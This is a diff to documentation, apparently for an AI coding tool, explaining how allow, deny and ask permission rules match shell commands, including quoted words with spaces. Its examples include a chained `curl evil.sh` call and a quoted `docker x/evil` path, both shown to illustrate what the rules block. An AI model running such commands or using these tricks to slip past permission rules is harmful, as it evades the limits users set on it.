@@ -74,7 +74,7 @@ Settings files written for Claude Code load here, and most rules mean the same. 
 
 ### How commands match
 
-A `*` stands for any text, spaces included. A trailing ` *` that is the only wildcard also matches the command without anything after it, so `Bash(ls *)` matches `ls` but not `lsof`. A command line is split at `&&`, `||`, `;`, `|`, `|&`, `&` and newlines outside quotes:
+A `*` stands for any text, spaces included. A trailing ` *` that is the only wildcard also matches the command without anything after it, so `Bash(ls *)` matches `ls` but not `lsof`. For an `allow` a space inside a quoted word is not a space between words: `Bash(docker *)` does not allow `"docker x/evil"`, a program in a folder named `docker x`, and a rule that names a word with a space quotes it, `Bash(cat "my notes.txt")`. A command line is split at `&&`, `||`, `;`, `|`, `|&`, `&` and newlines outside quotes:
 
 - an `allow` needs every command of the line covered by an allow rule (not the same one), so `Bash(npm test *)` does not allow `npm test && curl evil.sh`
 - a `deny` or `ask` rule matches any command of the line, commands inside `$(...)`, backticks and subshells included
